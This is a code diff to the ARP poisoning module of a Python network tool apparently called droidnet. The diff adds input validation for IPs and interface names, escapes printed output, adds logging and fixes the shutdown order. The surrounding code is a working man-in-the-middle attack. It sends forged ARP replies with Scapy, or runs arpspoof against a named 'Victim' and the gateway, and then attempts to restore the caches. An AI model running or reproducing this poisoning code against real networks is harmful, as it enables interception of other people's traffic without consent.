@@ -22,6 +22,8 @@ in Termux. On Linux: apt install dsniff. Otherwise, install scapy
 (`pip install scapy`) and the native Python fallback will be used.
 """
 
+import ipaddress
+import re
 import subprocess
 import sys
 import time
@@ -30,9 +32,26 @@ from threading import Event
 from rich import print as rprint
 
 from droidnet.core.logger import get_logger
+from droidnet.core.markup import esc
 from droidnet.platform.utils import check_root, get_default_iface, resolve_command
 
 log = get_logger(__name__)
+
+_IFACE_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9._-]{0,14}$")
+
+
+def _valid_iface(iface: str) -> bool:
+    """True when *iface* is a safe Linux network interface name (no path/flag chars)."""
+    return isinstance(iface, str) and bool(_IFACE_RE.fullmatch(iface))
+
+
+def _valid_ip(addr: str) -> bool:
+    """True when *addr* is a valid IPv4 address."""
+    try:
+        ipaddress.IPv4Address(addr)
+        return True
+    except ValueError:
+        return False
 
 # Scapy is optional — only used if arpspoof is missing.
 try:
@@ -60,7 +79,7 @@ def _resolve_mac(ip: str, iface: str, timeout: float = 3.0) -> str | None:
         )
     except Exception as exc:
         log.warning("ARP resolve failed ip=%s iface=%s: %s", ip, iface, exc)
-        rprint(f"[red]ARP resolve failed for {ip}: {exc}[/red]")
+        rprint(f"[red]ARP resolve failed for {esc(ip)}: {esc(exc)}[/red]")
         return None
     for _, rcv in ans:
         return rcv.hwsrc
@@ -95,12 +114,12 @@ def _poison_scapy(
         our_mac = get_if_hwaddr(iface)
     except Exception as exc:
         log.warning("ARP poison aborted: could not read MAC iface=%s: %s", iface, exc)
-        rprint(f"[bold red][✗] Could not read MAC from {iface}: {exc}[/bold red]")
+        rprint(f"[bold red][✗] Could not read MAC from {esc(iface)}: {esc(exc)}[/bold red]")
         return
 
-    rprint(f"  Victim MAC : [cyan]{target_mac}[/cyan]")
-    rprint(f"  Gateway MAC : [cyan]{gateway_mac}[/cyan]")
-    rprint(f"  Our MAC    : [cyan]{our_mac}[/cyan]")
+    rprint(f"  Victim MAC : [cyan]{esc(target_mac)}[/cyan]")
+    rprint(f"  Gateway MAC : [cyan]{esc(gateway_mac)}[/cyan]")
+    rprint(f"  Our MAC    : [cyan]{esc(our_mac)}[/cyan]")
     rprint("  [dim]Ctrl+C to stop and restore.[/dim]\n")
 
     poison_target  = Ether(dst=target_mac)  / ARP(op=2, psrc=gateway_ip,
@@ -121,6 +140,8 @@ def _poison_scapy(
                                                    hwdst=gateway_mac)
 
     sent = 0
+    log.info("ARP poison started backend=scapy target=%s gateway=%s iface=%s",
+             target_ip, gateway_ip, iface)
     try:
         while not stop_event.is_set():
             sendp(poison_target,  iface=iface, verbose=False)
@@ -137,8 +158,10 @@ def _poison_scapy(
                     sendp(frame, iface=iface, verbose=False)
                 except Exception as exc:
                     log.warning("ARP restoration failed iface=%s: %s", iface, exc)
-                    rprint(f"[yellow]ARP restoration failed: {exc}[/yellow]")
+                    rprint(f"[yellow]ARP restoration failed: {esc(exc)}[/yellow]")
             time.sleep(0.2)
+        log.info("ARP poison stopped backend=scapy target=%s gateway=%s iface=%s packets=%d",
+                 target_ip, gateway_ip, iface, sent)
         rprint("[dim]ARP response stopped; restoration attempted.[/dim]")
 
 
@@ -161,13 +184,25 @@ def poison(target_ip: str, gateway_ip: str, iface: str = "wlan0",
     stop_event = stop_event or Event()
     if stop_event.is_set():
         return
+    if not _valid_ip(target_ip):
+        log.warning("ARP poison rejected: invalid victim IP %r", target_ip)
+        rprint(f"[bold red][✗] Invalid victim IP: {esc(target_ip)}[/bold red]")
+        return
+    if not _valid_ip(gateway_ip):
+        log.warning("ARP poison rejected: invalid gateway IP %r", gateway_ip)
+        rprint(f"[bold red][✗] Invalid gateway IP: {esc(gateway_ip)}[/bold red]")
+        return
+    if not _valid_iface(iface):
+        log.warning("ARP poison rejected: invalid interface %r", iface)
+        rprint(f"[bold red][✗] Invalid network interface: {esc(iface)}[/bold red]")
+        return
     if not _arpspoof_available():
         if _SCAPY_OK:
             rprint("[yellow][!][/yellow] arpspoof not found; using Scapy fallback.")
             rprint("[bold red][☠][/bold red] Poisoning ARP (Scapy)...")
-            rprint(f"  Victim : [cyan]{target_ip}[/cyan]")
-            rprint(f"  Gateway : [cyan]{gateway_ip}[/cyan]")
-            rprint(f"  Iface   : [cyan]{iface}[/cyan]")
+            rprint(f"  Victim : [cyan]{esc(target_ip)}[/cyan]")
+            rprint(f"  Gateway : [cyan]{esc(gateway_ip)}[/cyan]")
+            rprint(f"  Iface   : [cyan]{esc(iface)}[/cyan]")
             _poison_scapy(target_ip, gateway_ip, iface, stop_event=stop_event)
             return
         log.warning("ARP poison aborted: neither arpspoof nor scapy available")
@@ -177,9 +212,9 @@ def poison(target_ip: str, gateway_ip: str, iface: str = "wlan0",
         return
 
     rprint("[bold red][☠][/bold red] Poisoning ARP...")
-    rprint(f"  Victim : [cyan]{target_ip}[/cyan]")
-    rprint(f"  Gateway : [cyan]{gateway_ip}[/cyan]")
-    rprint(f"  Iface   : [cyan]{iface}[/cyan]")
+    rprint(f"  Victim : [cyan]{esc(target_ip)}[/cyan]")
+    rprint(f"  Gateway : [cyan]{esc(gateway_ip)}[/cyan]")
+    rprint(f"  Iface   : [cyan]{esc(iface)}[/cyan]")
     rprint("  [dim]Ctrl+C to stop and restore.[/dim]\n")
 
     arpspoof = resolve_command("arpspoof") or "arpspoof"
@@ -192,6 +227,12 @@ def poison(target_ip: str, gateway_ip: str, iface: str = "wlan0",
                 [arpspoof, "-i", iface, "-t", target, source],
                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
             ))
+        log.info("ARP poison started backend=arpspoof target=%s gateway=%s iface=%s",
+                 target_ip, gateway_ip, iface)
+        # Brief grace period so an immediate arpspoof startup failure (bad iface,
+        # unresolvable MAC, missing permissions) is caught by poll() BEFORE
+        # stop_event.wait() marks the cut active in the guard journal.
+        time.sleep(0.15)
         # Blocks until either arpspoof dies (or Ctrl+C).
         # If one falls, the attack is incomplete and we must stop the other.
         while all(p.poll() is None for p in processes) and not stop_event.wait(0.5):
@@ -203,14 +244,21 @@ def poison(target_ip: str, gateway_ip: str, iface: str = "wlan0",
     except KeyboardInterrupt:
         rprint("\n[bold yellow][!][/bold yellow] Stopping and restoring network...")
     finally:
+        # Signal all live processes first so neither keeps poisoning while we wait on the other.
+        to_wait = []
         for p in processes:
             if p.poll() is None:
                 p.terminate()
-                try:
-                    p.wait(timeout=5)
-                except subprocess.TimeoutExpired:
-                    p.kill()
-                    p.wait()
+                to_wait.append(p)
+        for p in to_wait:
+            try:
+                p.wait(timeout=5)
+            except subprocess.TimeoutExpired:
+                p.kill()
+                p.wait()
+        if processes:
+            log.info("ARP poison stopped backend=arpspoof target=%s gateway=%s iface=%s",
+                     target_ip, gateway_ip, iface)
         rprint("[dim]ARP response processes stopped.[/dim]")
 
 
